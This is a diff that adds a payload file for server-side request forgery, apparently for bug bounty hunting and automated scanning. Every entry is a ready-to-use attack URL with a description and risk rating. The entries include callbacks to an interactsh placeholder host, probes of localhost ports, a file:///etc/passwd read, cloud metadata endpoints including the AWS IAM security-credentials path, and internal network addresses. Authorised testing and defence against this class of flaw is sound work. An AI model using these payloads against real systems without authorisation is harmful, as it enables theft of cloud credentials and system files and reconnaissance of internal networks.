@@ -1,0 +1,108 @@
+# SSRF Payloads for Bug Bounty and Automation
+#
+# This file contains a list of SSRF payloads for various scenarios, including:
+# - Basic discovery
+# - Error-based probing
+# - Cloud metadata endpoints
+# - Internal IP addresses
+#
+# Each payload includes a short description, risk level, and a blind indicator
+# for use with tools like Burp Collaborator or Interactsh.
+#
+# Blind Indicator: {{interactsh-url}}
+#
+# ---
+#
+# ## Basic Discovery
+#
+# These payloads are designed to be stealthy and are useful for initial SSRF detection.
+#
+# ---
+#
+# Payload: http://{{interactsh-url}}
+# Description: Basic callback to detect if the server is making external requests.
+# Risk: Low
+#
+# Payload: https://{{interactsh-url}}
+# Description: Basic callback using HTTPS to detect if the server is making external requests.
+# Risk: Low
+#
+# Payload: http://www.google.com/
+# Description: A common domain that is often whitelisted. Useful for checking if external requests are allowed.
+# Risk: Low
+#
+# ## Error-Based Probing
+#
+# These payloads are designed to trigger errors that can reveal information about the server or its environment.
+#
+# ---
+#
+# Payload: http://localhost:22
+# Description: Attempts to connect to the local SSH port. May cause a connection refused error.
+# Risk: Medium
+#
+# Payload: http://localhost:80
+# Description: Attempts to connect to the local HTTP port.
+# Risk: Medium
+#
+# Payload: http://localhost:443
+# Description: Attempts to connect to the local HTTPS port.
+# Risk: Medium
+#
+# Payload: http://127.0.0.1:80
+# Description: Attempts to connect to the local HTTP port using the loopback address.
+# Risk: Medium
+#
+# Payload: file:///etc/passwd
+# Description: Attempts to read the /etc/passwd file. This is a common way to test for local file inclusion (LFI) via SSRF.
+# Risk: High
+#
+# ## Cloud Metadata Endpoints
+#
+# These payloads are designed to access cloud metadata endpoints, which can reveal sensitive information about the cloud environment.
+#
+# ---
+#
+# ### Amazon Web Services (AWS)
+#
+# Payload: http://169.254.169.254/latest/meta-data/
+# Description: Attempts to access the AWS metadata endpoint.
+# Risk: High
+#
+# Payload: http://169.254.169.254/latest/user-data/
+# Description: Attempts to access the AWS user data endpoint.
+# Risk: High
+#
+# Payload: http://169.254.169.254/latest/meta-data/iam/security-credentials/
+# Description: Attempts to access AWS IAM security credentials.
+# Risk: Critical
+#
+# ### Google Cloud Platform (GCP)
+#
+# Payload: http://metadata.google.internal/computeMetadata/v1/
+# Description: Attempts to access the GCP metadata endpoint. Requires the "Metadata-Flavor: Google" header.
+# Risk: High
+#
+# ### Microsoft Azure
+#
+# Payload: http://169.254.169.254/metadata/instance?api-version=2021-02-01
+# Description: Attempts to access the Azure instance metadata endpoint.
+# Risk: High
+#
+# ## Internal IP Addresses
+#
+# These payloads are designed to scan for internal services and hosts.
+#
+# ---
+#
+# Payload: http://192.168.1.1
+# Description: A common internal IP address for routers and gateways.
+# Risk: Medium
+#
+# Payload: http://10.0.0.1
+# Description: A common internal IP address for routers and gateways in larger networks.
+# Risk: Medium
+#
+# Payload: http://172.16.0.1
+# Description: A common internal IP address for routers and gateways in medium-sized networks.
+# Risk: Medium
